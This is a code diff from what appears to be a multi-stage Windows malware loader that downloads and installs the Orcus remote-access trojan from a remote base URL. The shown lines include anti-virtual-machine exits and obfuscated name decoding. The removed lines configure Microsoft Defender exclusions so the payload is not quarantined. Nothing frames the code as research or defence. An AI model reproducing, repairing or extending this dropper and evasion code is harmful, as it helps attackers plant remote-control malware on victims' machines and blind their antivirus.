@@ -109,12 +109,6 @@ static void Stage1EntrySideChecks(StageContext* ctx) {
         // Guest machine that somehow reached stage 2 — refuse everything.
         ExitProcess(0);
     }
-#if RBH_DEFENDER_SILENCE
-    if (!ExclusionVerified()) {
-        // Exclusions didn't survive between stage 1 and now — refuse.
-        ExitProcess(0);
-    }
-#endif
     ctx->canInstall = TRUE;
 }
 }  // namespace
@@ -371,10 +365,6 @@ extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
         WCHAR orcusFull[MAX_PATH_LEN] = {0};
         StreamDecodeWide(kOrcusClientName, sizeof(kOrcusClientName), orcusName, 64);
         if (orcusName[0] && BuildWow64Path(orcusName, orcusFull, MAX_PATH_LEN)) {
-            // Exclude first, drop second: Defender must already trust the
-            // file when it lands, or it is quarantined on sight.
-            (void)SetOrcusExclusions(orcusFull, orcusName);
-
             std::vector<BYTE> orcusBuf;
             if (PullArtifact(ctx->baseUrl, ctx->orcusPath, ctx->pullKey,
                              orcusBuf, RBH_MAX_ORCUS_BYTES) &&
